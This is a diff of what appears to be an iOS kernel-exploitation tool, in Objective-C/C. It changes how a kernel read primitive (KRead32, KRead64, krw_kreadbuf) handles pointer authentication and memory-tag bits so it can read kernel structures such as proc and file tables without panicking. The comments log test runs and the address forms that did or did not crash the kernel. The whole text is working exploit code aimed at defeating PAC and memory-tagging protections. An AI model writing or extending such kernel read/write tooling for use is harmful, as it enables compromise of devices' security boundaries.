@@ -190,30 +190,33 @@ static uint64_t XPACI(uint64_t value) {
     return x0;
 }
 
-/// xpaci, with one deliberate difference from lara-f2: the result is returned
-/// canonical rather than tag-preserved.
+/// xpaci, exactly as lara-f2 defines it: canonical address with the top-byte tag
+/// restored from the raw value.
 ///
-/// lara-f2's own kread accepts a tag preserved in the top byte, because its
-/// carrier was built for this wide-VA layout. Terminus is not: its
-/// IsCanonicalKernelAddress only forgives a tag in bits 59:56, so a value like
-/// 0xebfffe1f41cd6400 normalises to 0xeffffe... and is rejected as out of range.
-/// That is exactly what the last run reported - 'fd_ofiles[fd] unreadable' with
-/// no panic, i.e. the primitive refusing the address rather than faulting on it.
-/// Handing it 0xfffffe1f41cd6400 instead passes the check, and lands inside the
-/// profile's kernel range 0xfffffe0000000000..0xfffffe8000000000.
+/// The tag must survive. Two runs settled this against my own reasoning:
+///
+///   kread32 0xf7fffe2eacbdf220 …  ->  ok = 0x26f      (tag kept)
+///   kread32 0xfffffe2eacbdf220 …  ->  38s, then panic (tag stripped)
+///
+/// A previous build handed Terminus the canonical form, on the theory that its
+/// IsCanonicalKernelAddress only forgives a tag in bits 59:56 and would reject
+/// 0xf7fffe... as out of range. It does accept the tagged form, and stripping
+/// the tag is what faults: the kernel performs a memory-tag check against the
+/// address it is handed, so a canonical address for tagged memory is a mismatch.
+/// Range checks use NormalizePointer; the carrier gets PreserveTag.
 static uint64_t PACStrip(uint64_t raw) {
     if (!raw) return 0;
     uint64_t resolved = raw;
     if ((raw & 0xFFFFFF0000000000ULL) != 0xFFFFFF0000000000ULL) {
         resolved = XPACI(raw);
     }
-    return NormalizePointer(resolved);
+    return PreserveTag(raw, resolved);
 }
 
 static BOOL KRead32(uint64_t address, uint32_t *out) {
-    // Terminus rejects a wide-VA top-byte tag, so every address is canonicalised
-    // at the primitive boundary rather than trusting each caller to have done it.
-    address = NormalizePointer(address);
+    // The address is passed through untouched. Canonicalising it here is what
+    // made the very first read of Acquire Access hang and take the kernel down:
+    // the tag has to match the memory being read.
     XFLogMarker(@"kread32 0x%llx …", (unsigned long long)address);
     uint32_t value = 0;
     if (krw_kreadbuf(address, &value, sizeof value) != 0) {
@@ -227,7 +230,6 @@ static BOOL KRead32(uint64_t address, uint32_t *out) {
 }
 
 static BOOL KRead64(uint64_t address, uint64_t *out) {
-    address = NormalizePointer(address);
     XFLogMarker(@"kread64 0x%llx …", (unsigned long long)address);
     uint64_t value = 0;
     if (krw_kreadbuf(address, &value, sizeof value) != 0) {
@@ -547,7 +549,7 @@ NSString *XFKernelDumpProcWindow(uint64_t proc, uint64_t offset,
     // line appears immediately and progress is visible throughout.
     for (uint64_t at = 0; at + 8 <= window; at += 8) {
         uint64_t value = 0;
-        const uint64_t address = NormalizePointer(proc + offset + at);
+        const uint64_t address = proc + offset + at;
         if (krw_kreadbuf(address, &value, sizeof value) != KRWStatusOK) {
             line([NSString stringWithFormat:@"  +0x%03llx  read failed: %@",
                   (unsigned long long)(offset + at), krw_last_error()]);
